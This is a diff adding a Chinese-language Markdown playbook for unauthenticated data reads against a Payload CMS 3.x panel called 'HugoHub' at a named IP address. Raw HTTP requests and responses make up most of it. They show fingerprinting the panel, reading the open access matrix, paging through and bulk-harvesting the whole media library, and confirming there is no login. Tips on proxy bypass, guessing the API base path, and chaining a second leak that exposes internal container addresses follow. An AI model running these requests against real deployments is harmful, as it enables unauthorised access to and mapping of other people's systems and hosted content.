@@ -1,0 +1,54 @@
+# HugoHub / Payload CMS 3.x 未授权 REST 读取（可复现记录）
+
+## 指纹
+- HTTP :3000 返回 Next.js 面板（basePath /hugohub，API 前缀 /hugohub-api）
+- GET /hugohub-api/access 匿名 200 → JSON 权限矩阵，Payload CMS 3.x 特征
+- media 直链托管在 07b92fca-33.hugohub.net（Payload 默认 upload → 对象存储）
+
+## 步骤 1：读权限矩阵
+```
+GET /hugohub-api/access HTTP/1.1
+Host: 154.219.114.186:3000
+Accept: application/json
+
+HTTP/1.1 200
+Content-Type: application/json
+
+{"collections":{
+  "media":  {"read":true,"create":false,...},
+  "posts":  {"read":true,...},
+  "users":  {"read":false,"create":false,...}
+}}
+```
+结论：media/posts 匿名读，users 全禁 → 只能做只读资产测绘。
+
+## 步骤 2：全量拖媒体库
+```
+GET /hugohub-api/media?limit=100&page=1 HTTP/1.1
+Host: 154.219.114.186:3000
+Accept: application/json
+
+HTTP/1.1 200
+
+{"docs":[{"id":"01a0bdd6-9b32-73e3-a5cb-9d9f3e3c6eea",
+          "alt":"拷贝漫画",
+          "filename":"770bb56f.webp",
+          "url":"https://07b92fca-33.hugohub.net/hugohub-api/media/file/770bb56f.webp"}],
+ "totalDocs":113,"totalPages":38}
+```
+page=2 … page=38 同样 200，累计 113 条，覆盖 44 个托管站点名。
+
+## 步骤 3：鉴权面基线（证明未登录）
+```
+GET /hugohub-api/users/me  → 200 {"user":null}
+GET /hugohub-api/users     → 403 {"message":"您无权执行此操作。"}
+```
+
+## 复现要点
+- curl 必须 `--noproxy '*'`（平台出口直连）。
+- 前缀不是根路径：basePath 从首页/静态资源里提，常见四种形态 root、/api、/<base>-api、/<base>/api。
+- 页面 200 但是 HTML = SPA fallback，说明前缀打错，不是命中。
+- 若 access 也 401，则该面板开了全局 requireAuth，此法失效。
+
+## 关联条目
+- `hugohub-payload-migrations-501-internal-container-url-leak`：同产品另一利用点，GET `/<base>-api/payload-migrations` 回 501 并把内部容器 URL（`https://<12hex>:3000/...`）写进 message，泄露容器短 ID 与内部端口。两者可并用：/access 判 ACL 开放面，payload-migrations 给容器定位锚点。
